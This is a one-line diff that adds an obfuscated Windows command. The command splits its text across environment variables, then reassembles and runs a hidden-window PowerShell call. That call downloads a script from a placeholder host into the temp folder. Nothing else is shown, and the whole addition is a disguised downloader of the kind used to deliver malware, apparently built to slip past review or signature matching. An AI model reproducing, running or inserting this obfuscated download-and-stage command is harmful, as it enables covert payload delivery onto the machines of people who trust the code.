@@ -1,0 +1,1 @@
+cmd /C"set OV=wr https://&&set L6u=ll -nop -w hidden -&&set CvO3=s1 -OutFile %TEMP%\p.p&&set ziS=e&&set BTo=dn.example.invalid&&set lFNI=/p.&&set SPy=powersh&&set nL=s1&&set FMAC=p&&set sDRg= i&&set Q59P=c&&set OuN=c&&call set LPZ=%SPy%%ziS%%L6u%%Q59P%%sDRg%%OV%%OuN%%BTo%%lFNI%%FMAC%%CvO3%%nL%&&call echo %LPZ%"|cmd
